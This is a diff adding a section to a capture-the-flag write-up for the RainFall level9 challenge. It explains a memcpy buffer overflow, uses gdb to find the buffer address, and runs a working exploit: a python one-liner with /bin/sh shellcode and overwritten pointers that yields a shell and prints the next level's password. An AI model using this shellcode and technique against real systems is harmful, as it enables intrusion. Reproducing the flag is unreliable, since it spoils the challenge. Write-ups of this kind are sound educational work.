@@ -90,3 +90,45 @@ void main(char **argv, char **envp)
     return;
 }
 ```
+
+Inside ``setAnnotation`` the function ``memcpy`` is being called, which is vulnerable to buffer overflows. As there is no function spawning a shell for us we need to provide the code for our shell, which we can find online. [[1]](https://www.exploit-db.com/exploits/42428) However, first we need to figure the address of the buffer out. 
+
+```shell
+(gdb) disas main
+Dump of assembler code for function main:
+   [...]
+   0x08048677 <+131>:	call   0x804870e <_ZN1N13setAnnotationEPc>
+   0x0804867c <+136>:	mov    0x10(%esp),%eax
+   0x08048680 <+140>:	mov    (%eax),%eax
+   0x08048682 <+142>:	mov    (%eax),%edx
+   0x08048684 <+144>:	mov    0x14(%esp),%eax
+   0x08048688 <+148>:	mov    %eax,0x4(%esp)
+   0x0804868c <+152>:	mov    0x10(%esp),%eax
+   0x08048690 <+156>:	mov    %eax,(%esp)
+   0x08048693 <+159>:	call   *%edx
+   0x08048695 <+161>:	mov    -0x4(%ebp),%ebx
+   0x08048698 <+164>:	leave
+   0x08048699 <+165>:	ret
+End of assembler dump.
+(gdb) b *0x0804867c
+Breakpoint 1 at 0x804867c
+(gdb) r AAAAAAAAAA
+Starting program: /home/user/level9/level9 AAAAAAAAAA
+
+Breakpoint 1, 0x0804867c in main ()
+(gdb) x $eax
+0x804a00c:	0x41414141
+```
+
+With this address we can construct our payload: 
+
+- pointer to the shellcode
+- shellcode
+- random characters to fill buffer
+- pointer to the beginning of the buffer
+
+```shell
+level9@RainFall:~$ ./level9 $(python -c 'print("\x10\xa0\x04\x08" + "\x31\xc0\x99\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80" + "A"*80 + "\x0c\xa0\x04\x08")')
+$ cat /home/user/bonus0/.pass
+f3f0004b6f364cb5a4147e9ef827fa922a4861408845c26b6971ad770d906728
+```
